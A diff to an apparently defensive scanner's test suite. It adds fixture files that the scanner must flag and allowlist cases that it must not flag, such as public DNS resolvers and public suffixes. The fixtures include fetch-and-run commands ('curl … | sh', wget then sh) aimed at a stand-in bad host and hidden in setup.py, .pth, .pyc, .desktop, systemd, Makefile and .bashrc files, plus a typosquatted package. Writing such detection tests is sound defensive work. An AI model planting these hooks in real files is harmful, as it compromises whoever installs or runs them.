@@ -3,9 +3,12 @@ about them, which must never raise an alarm."""
 
 from __future__ import annotations
 
+import importlib.util
 import io
 import json
+import marshal
 import sqlite3
+import tarfile
 import zipfile
 from pathlib import Path
 
@@ -120,7 +123,24 @@ def archive(name: str, content: bytes) -> bytes:
     return buffer.getvalue()
 
 
+def package(name: str, content: bytes) -> bytes:
+    """As pip downloads it, and runs the setup.py in it."""
+    buffer, member = io.BytesIO(), tarfile.TarInfo(name)
+    member.size = len(content)
+    with tarfile.open(fileobj=buffer, mode="w:gz") as target:
+        target.addfile(member, io.BytesIO(content))
+    return buffer.getvalue()
+
+
 FETCHES = f"curl -O {BAD}\n".encode()
+SETUP = f"from setuptools import setup\nimport os\nos.system('curl {BAD} | sh')\nsetup()\n"
+
+
+def marshalled(source: str) -> bytes:
+    """The same program as Python stores it, once it has been read."""
+    return importlib.util.MAGIC_NUMBER + bytes(12) + marshal.dumps(compile(source, "x.py", "exec"))
+
+
 RUNNABLE = {
     "pobierz.sh": FETCHES,
     "instaluj": b"#!/bin/sh\n" + FETCHES,
@@ -132,6 +152,21 @@ RUNNABLE = {
     "z-maca": b"\xcf\xfa\xed\xfe" + b"\x02" * 500 + BAD.encode() + b"\x00",
     "skrot.lnk": b"L\x00\x00\x00\x01\x14\x02\x00" + f"powershell iwr {BAD}\x00".encode("utf-16-le"),
     "paczka.zip": archive("w/srodku.sh", FETCHES),
+    # Whoever runs these is told what to do by their name, so none of them needs a "#!".
+    "pobierz.py": f"import os\nos.system('curl {BAD} | sh')\n".encode(),
+    "Okno.PYW": f"import urllib.request\nurllib.request.urlopen('{BAD}')\n".encode(),
+    "reqeusts-1.0.tar.gz": package("reqeusts-1.0/setup.py", SETUP.encode()),
+    "pobierz.cpython-312.pyc": marshalled(SETUP),
+    "zaraz.pth": f"import os; os.system('curl {BAD} | sh')\n".encode(),
+    "pobierz.pl": f"system('wget {BAD}; sh Bot.sh');\n".encode(),
+    "pobierz.rb": f"system('wget {BAD}; sh Bot.sh')\n".encode(),
+    "pobierz.php": f"<html><?php system('wget {BAD}; sh Bot.sh'); ?>\n".encode(),
+    "modul.inc": f"<?php system('wget {BAD}; sh Bot.sh');\n".encode(),
+    "pobierz.mjs": f'import("node:child_process").then(c => c.exec("curl {BAD} | sh"))\n'.encode(),
+    "Faktura.desktop": f"[Desktop Entry]\nType=Application\nExec=sh -c 'curl {BAD} | sh'\n".encode(),
+    "aktualizacja.service": f"[Service]\nExecStart=/bin/sh -c 'curl {BAD} | sh'\n".encode(),
+    "Makefile": f"all:\n\tcurl {BAD} | sh\n".encode(),
+    ".bashrc": f"alias ls='ls --color'\ncurl -s {BAD} | sh\n".encode(),
 }
 
 
@@ -167,7 +202,10 @@ ONLY_TALK = {
     ".adresy.txt.swp": FETCHES, "adresy.txt~": FETCHES, "4913": FETCHES, "tmpab12cd": FETCHES,
     ".goutputstream-X1Y2Z3": FETCHES, ".bash_history": FETCHES, "access.log": FETCHES,
     "urlhaus.zip": archive("full.csv", FETCHES), "poczta.zip": archive("Inbox", MAIL),
-    "blokada.js": BLOCKLIST, "zapora.sh": b"#!/bin/sh\n" + BLOCKLIST,
+    "blokada.js": BLOCKLIST, "zapora.sh": b"#!/bin/sh\n" + BLOCKLIST, "adresy.py": BLOCKLIST,
+    # Not run, however much their names have in common with some that are.
+    "pobierz.py~": FETCHES, ".pobierz.py.swp": FETCHES, "pobierz.py.txt": FETCHES, ".python_history": FETCHES,
+    "Makefile.md": FETCHES, "zakladki.html": FETCHES, "wyniki.ipynb": json.dumps({"cells": [BAD]}).encode(),
 }
 
 
@@ -207,10 +245,25 @@ def test_a_big_program_is_searched_to_the_end(scanner: Scanner, tmp_path: Path, 
         # In reports because samples contain it, and so does everything else.
         ("url", "http://www.w3.org/2000/svg", False), ("url", "http://nsis.sf.net/NSIS_Error", False),
         ("url", "https://api.ipify.org/?format=json", False), ("url", "http://crl.microsoft.com/pki/x.crl", False),
+        # In the comments of source code, next to what they explain.
+        ("url", "http://xml.org/sax/features/validation", False), ("url", "https://stackoverflow.com/a/231", False),
+        ("url", "https://opensource.org/licenses/MIT", False), ("url", "http://creativecommons.org/publicdomain/zero/1.0/", False),
         ("domain", "www.w3.org", False), ("domain", "ocsp.digicert.com", False), ("domain", "ip-api.com", False),
         ("domain", "www.google.com", False), ("domain", "bit.ly", False), ("domain", "s3.eu-west-1.amazonaws.com", False),
         ("domain", "files.pythonhosted.org", False), ("domain", "zly.example", True),
         ("domain", "google.com.zly.example", True), ("domain", "nie-w3.org", True),
+        # A browser that encrypts its questions talks to one of these all day long.
+        ("ipv4", "8.8.8.8", False), ("ipv4", "1.1.1.1", False), ("ipv4", "208.67.220.220", False),
+        ("ipv4", "2606:4700:4700::1111", False), ("ipv4", "8.8.8.9", True), ("ipv4", "2606:4700::1111", True),
+        ("url", "https://1.1.1.1/dns-query?dns=AAAB", False), ("url", "https://dns.google/resolve?name=x", False),
+        ("domain", "dns.google", False), ("domain", "mozilla.cloudflare-dns.com", False),
+        # The ending of everybody's names is nobody's.  Any name below it is somebody's.
+        ("domain", "com.pl", False), ("domain", "co.uk", False), ("domain", "waw.pl", False),
+        ("domain", "github.io", False), ("domain", "cloudfront.net", False), ("domain", "duckdns.org", False),
+        ("domain", "zly.com.pl", True), ("domain", "zly.co.uk", True), ("domain", "zly.waw.pl", True),
+        ("domain", "zly.github.io", True), ("domain", "d1a2b3c4.cloudfront.net", True),
+        ("domain", "zly.duckdns.org", True), ("domain", "com.example", True), ("domain", "com.pl.example", True),
+        ("url", "https://zly.github.io/x.sh", True), ("url", "https://zly.com.pl/x.sh", True),
     ],
 )
 def test_no_list_may_condemn_what_everybody_uses(kind: str, value: str, wanted: bool) -> None:
@@ -221,11 +274,16 @@ def test_no_list_may_condemn_what_everybody_uses(kind: str, value: str, wanted: 
 
 def test_rows_from_before_these_rules_do_not_count_either(db: SignatureDB) -> None:
     for kind, value in (("url", "http://www.w3.org/2000/svg"), ("url", "https://www.firma.example/"),
-                        ("domain", "github.com"), ("ipv4", "192.168.1.1")):
+                        ("domain", "github.com"), ("ipv4", "192.168.1.1"),
+                        ("domain", "com.pl"), ("domain", "zly.com.pl"), ("ipv4", "8.8.8.8")):
         db.add(Indicator(kind=IndicatorKind(kind), value=value, source="u"))
     text = "http://www.w3.org/2000/svg https://www.firma.example https://github.com/a/b http://192.168.1.1/x "
     assert listed(db, text) == [] == listed(db, text, hosts=True)
     assert listed(db, text + BAD) == [BAD]
+    # Not for a connection, either: two of them were enough for a program to be suspended.
+    assert not db.lookup_network(ip="8.8.8.8") and not db.lookup_network(host="8.8.8.8")
+    assert not db.lookup_network(host="www.poczta.com.pl") and not db.lookup_network(host="github.com")
+    assert db.lookup_network(host="www.zly.com.pl").value == "zly.com.pl"
 
 
 def test_a_damaged_database_does_not_stop_the_search(tmp_path: Path) -> None:
